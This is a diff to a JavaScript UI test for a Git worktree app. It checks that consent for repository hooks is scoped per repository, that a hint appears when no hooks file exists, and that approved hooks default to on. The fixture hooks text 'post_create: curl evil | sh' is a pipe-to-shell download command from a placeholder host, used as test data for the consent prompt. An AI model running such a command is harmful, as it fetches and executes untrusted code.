@@ -97,7 +97,7 @@ const fixture = {
     {path:REPO,name:"GitPulse",branch:"main",head:"f".repeat(40),is_main:true,is_bare:false,is_detached:false,is_locked:false,is_prunable:false,dirty_files:1},
     {path:`${REPO}/.claude/worktrees/${LONG_WORKTREE}`,name:LONG_WORKTREE,branch:`claude/${LONG_WORKTREE}`,head:"b".repeat(40),is_main:false,is_bare:false,is_detached:false,is_locked:false,is_prunable:false,dirty_files:wtDirty}],
   cmd_add_worktree: a => {wtCreates.push(a);return {output:{path:a.targetPath,cache_error:null,hook_error:null,hook_notice:null}};},
-  cmd_preview_worktree_hooks: () => ({...hooksFile}),
+  cmd_preview_worktree_hooks: a => (a.repoPath === REPO ? {...hooksFile} : null),
   cmd_approve_worktree_hooks: a => {hookApprovals.push(a.content);if(a.content===hooksFile.content)hooksFile={...hooksFile,approved:true};return null;},
   cmd_detect_competitor_hooks: () => competitorHooks.map(c => ({...c})),
   cmd_import_competitor_hooks: a => {
@@ -647,14 +647,23 @@ if(params.has("check")) {
     [...consent().querySelectorAll("button")].find(b=>b.textContent.trim()==="Approve these hooks").click();
     await waitFor(()=>consent()?.textContent.includes("Approved. Editing the file asks again."));
     check("approving the text on screen marks it approved",hookApprovals.at(-1)==="post_create: curl evil | sh");
-    // The consent belongs to the repository it was read for: another tab must
-    // not inherit a ticked box and the previous repository's hooks text.
+    // The consent belongs to the repository it was read for: another tab without
+    // an approved hooks file must not inherit a ticked box or the previous
+    // repository's hooks text, and shows a hint naming .waylode/hooks.json.
     await repoStore.openRepo("/fixture/other");await settle();
-    await repoStore.openRepo("/fixture/branches");await settle();
     await waitFor(()=>wtButton("Create worktree"));await openCreateDialog();
     check("a repository switch drops the hooks box and the previous repository's preview",
       formBox("Run repository hooks")?.checked===false&&!consent());
-    formBox("Run repository hooks").click();await waitFor(()=>consent()?.textContent.includes("post_create: curl evil | sh"));
+    formBox("Run repository hooks").click();await waitFor(()=>consent()?.textContent.includes(".waylode/hooks.json"));
+    check("a repository without a hooks file shows a hint naming .waylode/hooks.json",
+      consent().textContent.includes("This repository has no hooks file.")&&consent().textContent.includes(".waylode/hooks.json"));
+    // Returning to a repository whose hooks file is already approved defaults
+    // the checkbox to checked when the create dialog opens.
+    await repoStore.openRepo("/fixture/branches");await settle();
+    await waitFor(()=>wtButton("Create worktree"));await openCreateDialog();
+    await waitFor(()=>formBox("Run repository hooks")?.checked===true&&consent()?.textContent.includes("post_create: curl evil | sh"));
+    check("opening the create dialog in a repo with approved hooks defaults hooks on",
+      formBox("Run repository hooks")?.checked===true&&consent()?.textContent.includes("Approved. Editing the file asks again."));
     // Inline editor: add a pre_remove command and Save & Approve.
     wtHost.querySelector('[data-testid="worktree-hooks-edit-btn"]').click();
     await waitFor(()=>wtHost.querySelector('[data-testid="worktree-hooks-inline-editor"]'));
